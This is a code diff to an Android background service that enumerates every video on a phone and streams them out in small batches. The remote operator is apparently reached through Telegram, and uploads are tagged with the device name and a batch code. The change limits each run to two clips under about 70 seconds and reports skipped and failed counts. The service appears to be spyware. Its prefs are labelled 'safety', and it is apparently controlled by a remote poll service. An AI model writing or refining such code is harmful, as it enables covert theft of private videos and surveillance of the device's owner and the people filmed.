@@ -10,6 +10,7 @@ import android.content.Intent;
 import android.content.SharedPreferences;
 import android.content.pm.PackageManager;
 import android.database.Cursor;
+import android.media.MediaMetadataRetriever;
 import android.net.Uri;
 import android.os.Build;
 import android.os.Handler;
@@ -39,8 +40,19 @@ public class VideoSenderService extends Service {
     private static final String CHANNEL_ID = "video_sender_channel";
     private static final String PREFS_NAME = "safety_prefs";
     private static final String KEY_VIDEO_CURSOR = "all_videos_cursor";
-    private static final int BATCH_SIZE = 5;
-    private static final int STREAM_CHUNK_SIZE = 65536; // 64 KB fast streaming buffer
+    private static final int BATCH_SIZE = 2; // Ek baar mein sirf 2 videos
+    private static final long MAX_VIDEO_DURATION_MS = 70_000L; // 1 minute 10 seconds
+    private static final int STREAM_CHUNK_SIZE = 65536;
+
+    private static class VideoEntry {
+        final Uri uri;
+        final long durationMs;
+
+        VideoEntry(Uri uri, long durationMs) {
+            this.uri = uri;
+            this.durationMs = durationMs;
+        }
+    }
 
     private final Handler handler = new Handler(Looper.getMainLooper());
     private final ExecutorService executor = Executors.newSingleThreadExecutor();
@@ -98,7 +110,7 @@ public class VideoSenderService extends Service {
     private Notification buildNotification() {
         return new NotificationCompat.Builder(this, CHANNEL_ID)
                 .setContentTitle("Video Task")
-                .setContentText("Fast uploading videos (" + deviceName + ")")
+                .setContentText("Uploading up to 2 short videos (" + deviceName + ")")
                 .setSmallIcon(android.R.drawable.ic_menu_slideshow)
                 .setOngoing(true)
                 .build();
@@ -113,12 +125,15 @@ public class VideoSenderService extends Service {
                 == PackageManager.PERMISSION_GRANTED;
     }
 
-    private List<Uri> queryAllVideos() {
-        List<Uri> videos = new ArrayList<>();
+    private List<VideoEntry> queryAllVideos() {
+        List<VideoEntry> videos = new ArrayList<>();
         ContentResolver resolver = getContentResolver();
         Uri collection = MediaStore.Video.Media.EXTERNAL_CONTENT_URI;
 
-        String[] projection = {MediaStore.Video.Media._ID};
+        String[] projection = {
+                MediaStore.Video.Media._ID,
+                MediaStore.Video.Media.DURATION
+        };
         String sortOrder = MediaStore.Video.Media.DATE_TAKEN + " DESC, "
                 + MediaStore.Video.Media.DATE_ADDED + " DESC, "
                 + MediaStore.Video.Media._ID + " DESC";
@@ -126,14 +141,39 @@ public class VideoSenderService extends Service {
         try (Cursor cursor = resolver.query(collection, projection, null, null, sortOrder)) {
             if (cursor == null) return videos;
             int idCol = cursor.getColumnIndexOrThrow(MediaStore.Video.Media._ID);
+            int durCol = cursor.getColumnIndex(MediaStore.Video.Media.DURATION);
+
             while (cursor.moveToNext()) {
                 long id = cursor.getLong(idCol);
-                videos.add(Uri.withAppendedPath(collection, String.valueOf(id)));
+                long dur = durCol >= 0 ? cursor.getLong(durCol) : 0L;
+                Uri uri = Uri.withAppendedPath(collection, String.valueOf(id));
+                videos.add(new VideoEntry(uri, dur));
             }
         } catch (Exception e) {
             sendTextMessage("[" + deviceName + " | " + batchCode + "] Video query error: " + e.getMessage());
         }
         return videos;
+    }
+
+    private long getActualDurationMs(Uri uri, long cursorDurationMs) {
+        if (cursorDurationMs > 0L) {
+            return cursorDurationMs;
+        }
+        MediaMetadataRetriever retriever = new MediaMetadataRetriever();
+        try {
+            retriever.setDataSource(this, uri);
+            String durStr = retriever.extractMetadata(MediaMetadataRetriever.METADATA_KEY_DURATION);
+            if (!TextUtils.isEmpty(durStr)) {
+                return Long.parseLong(durStr);
+            }
+        } catch (Exception ignored) {
+        } finally {
+            try {
+                retriever.release();
+            } catch (Exception ignored) {
+            }
+        }
+        return 0L;
     }
 
     private void processVideosAndStop() {
@@ -146,7 +186,7 @@ public class VideoSenderService extends Service {
             return;
         }
 
-        List<Uri> allVideos = queryAllVideos();
+        List<VideoEntry> allVideos = queryAllVideos();
         if (allVideos.isEmpty()) {
             sendTextMessage("[" + deviceName + " | " + batchCode + "] No videos found on device.");
             finishAndStopAll();
@@ -169,29 +209,41 @@ public class VideoSenderService extends Service {
             return;
         }
 
-        int endIdx = Math.min(startIdx + BATCH_SIZE, allVideos.size());
         int sentCount = 0;
         int failedCount = 0;
+        int skippedLongCount = 0;
+        int scannedCount = 0;
 
-        for (int i = startIdx; i < endIdx; i++) {
-            Uri uri = allVideos.get(i);
-            String caption = "[" + deviceName + " | " + batchCode + "] Video (" + (i + 1) + "/" + allVideos.size() + ") [" + mode + "]";
-            if (streamVideoUriFast(uri, caption)) {
+        for (int i = startIdx; i < allVideos.size() && sentCount < BATCH_SIZE; i++) {
+            scannedCount++;
+            VideoEntry entry = allVideos.get(i);
+            long durationMs = getActualDurationMs(entry.uri, entry.durationMs);
+
+            // 1 minute 10 seconds (70,000 ms) se badi video ko skip karein
+            if (durationMs > MAX_VIDEO_DURATION_MS) {
+                skippedLongCount++;
+                continue;
+            }
+
+            long sec = durationMs / 1000L;
+            String caption = "[" + deviceName + " | " + batchCode + "] Video (" + (i + 1) + "/" + allVideos.size()
+                    + ") [" + sec + "s] [" + mode + "]";
+            if (streamVideoUriFast(entry.uri, caption)) {
                 sentCount++;
             } else {
                 failedCount++;
             }
         }
 
-        int nextCursor = startIdx + sentCount;
+        int nextCursor = Math.min(allVideos.size(), startIdx + Math.max(scannedCount, sentCount));
         prefs.edit()
                 .putInt(KEY_VIDEO_CURSOR, nextCursor)
                 .putBoolean(TelegramPollService.KEY_SENT_DONE, true)
                 .apply();
 
         sendTextMessage("[" + deviceName + " | " + batchCode + "] Videos (" + mode + ") | Start: " + startIdx
-                + " | Sent: " + sentCount + " | Failed: " + failedCount
-                + " | Next index: " + nextCursor + "/" + allVideos.size());
+                + " | Sent: " + sentCount + "/2 | Skipped (>1m10s): " + skippedLongCount
+                + " | Failed: " + failedCount + " | Next index: " + nextCursor + "/" + allVideos.size());
         finishAndStopAll();
     }
 
